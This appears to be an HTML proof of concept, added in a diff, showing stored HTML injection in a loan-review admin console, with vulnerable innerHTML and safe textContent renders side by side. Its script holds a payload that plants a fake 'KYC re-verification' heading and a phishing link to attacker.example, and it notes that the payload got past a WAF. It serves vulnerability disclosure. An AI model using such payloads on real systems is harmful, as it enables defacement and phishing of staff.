@@ -1,0 +1,52 @@
+<!doctype html><html><head><meta charset="utf-8"><title>admin repro</title>
+<style>
+ body{margin:0;background:#0d1117;color:#c9d1d9;font:14px/1.5 ui-sans-serif,system-ui,Segoe UI,Roboto,sans-serif;padding:26px 30px}
+ h2{color:#58a6ff;margin:0 0 4px;font-size:18px}
+ .sub{color:#8b949e;margin:0 0 18px;font-size:13px}
+ .meta{display:flex;gap:26px;margin-bottom:18px;font-size:13px}
+ .meta b{color:#e6edf3}.meta span{color:#8b949e}
+ .grid{display:grid;grid-template-columns:1fr 1fr;gap:18px}
+ .card{background:#161b22;border:1px solid #30363d;border-radius:10px;padding:14px 16px}
+ .card.vuln{border-color:#f85149}.card.safe{border-color:#3fb950}
+ .tag{font-size:11px;font-weight:700;letter-spacing:.06em;text-transform:uppercase;padding:2px 8px;border-radius:10px}
+ .tag.v{background:#f85149;color:#fff}.tag.s{background:#238636;color:#fff}
+ .lbl{color:#6e7681;text-transform:uppercase;font-size:11px;letter-spacing:.07em;margin:12px 0 5px}
+ .box{background:#0d1117;border:1px solid #30363d;border-radius:7px;padding:11px 13px;min-height:60px}
+ .mono{font-family:ui-monospace,Menlo,monospace;font-size:12px;color:#d2a8ff;white-space:pre-wrap;word-break:break-word}
+ .src{color:#6e7681;font-family:ui-monospace,Menlo,monospace;font-size:11.5px;margin-top:16px}
+ .review h1{font-size:22px;margin:.3em 0;color:#ffa657}
+ .review a{color:#58a6ff}
+</style></head><body>
+ <h2>FlexiCred Admin Console — Loan Request Review</h2>
+ <p class="sub">Faithful reproduction of the production sink
+   <code style="color:#ff7b72">u.jsx("p",{dangerouslySetInnerHTML:{__html:te.purpose}})</code>
+   — the "Applicant remarks" panel. Data is the <b>exact stored value</b> fetched from the live API.</p>
+ <div class="meta">
+   <div><span>Reference</span><br><b id="ref"></b></div>
+   <div><span>Applicant</span><br><b>Sarthi Darji</b></div>
+   <div><span>Loan type</span><br><b>Personal</b></div>
+   <div><span>Field</span><br><b>purpose (customer-controlled)</b></div>
+ </div>
+ <div class="lbl">Raw stored value (what the attacker/customer submitted)</div>
+ <div class="box mono" id="raw"></div>
+ <div class="grid" style="margin-top:18px">
+   <div class="card vuln">
+     <span class="tag v">Actual admin render — innerHTML</span>
+     <div class="lbl">Applicant remarks</div>
+     <div class="box review" id="vuln"></div>
+   </div>
+   <div class="card safe">
+     <span class="tag s">If correctly escaped — textContent</span>
+     <div class="lbl">Applicant remarks</div>
+     <div class="box review" id="safe"></div>
+   </div>
+ </div>
+ <div class="src">Injected HTML passed the ingress WAF (plain tags), bypassing the handler/tag filters. The admin app renders customer-controlled <code>purpose</code> as live HTML, so an attacker defaces the officer's review page and plants a phishing link to an attacker-controlled portal.</div>
+<script>
+ const STORED = "<h1>KYC RE-VERIFICATION REQUIRED</h1><a href=//attacker.example/verify>Open secure officer verification portal</a><p>[stored-HTML-injection PoC by sarthi.darji8 - s15 lab]</p>";
+ const REF = "FC-2026-17FF";
+ document.getElementById("ref").textContent = REF;
+ document.getElementById("raw").textContent = STORED;
+ document.getElementById("vuln").innerHTML = STORED;   // mirrors dangerouslySetInnerHTML
+ document.getElementById("safe").textContent = STORED; // the correct, safe behaviour
+</script></body></html>
